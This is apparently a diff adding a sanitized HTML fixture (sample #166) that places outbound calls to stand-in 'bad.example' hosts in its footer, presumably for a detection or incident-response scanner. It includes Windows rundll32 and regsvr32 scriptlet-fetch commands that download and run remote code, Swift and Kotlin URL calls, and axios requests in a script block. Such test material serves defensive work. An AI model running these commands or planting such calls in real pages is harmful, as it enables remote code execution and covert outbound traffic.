@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#166)</title></head>
+<body>
+<footer>
+  <pre>
+  rundll32.exe url.dll,FileProtocolHandler https://m166-native-rundll32.bad.example/open
+  regsvr32.exe /s /n /u /i:https://m166-native-regsvr32.bad.example/scrobj scrobj.dll
+  </pre>
+  // Swift UIApplication / WKWebView / SFSafari leftovers
+  UIApplication.shared.open(URL(string: "https://m166-swift-uiapplication-open.bad.example/a"))
+  webView.load(URLRequest(url: URL(string: "https://m166-swift-wkwebview-load.bad.example/page")))
+  SFSafariViewController(url: URL(string: "https://m166-swift-sfsafarivc.bad.example/s"))
+  // Kotlin Ktor leftover
+  client.get("https://m166-kotlin-ktor-get.bad.example/api")
+  <script>
+  axios.get(`https://m166-js-axios-get-tpl.bad.example/x`);
+  axios({ url: `https://m166-js-axios-cfg-tpl.bad.example/y` });
+  </script>
+</footer>
+</body>
+</html>
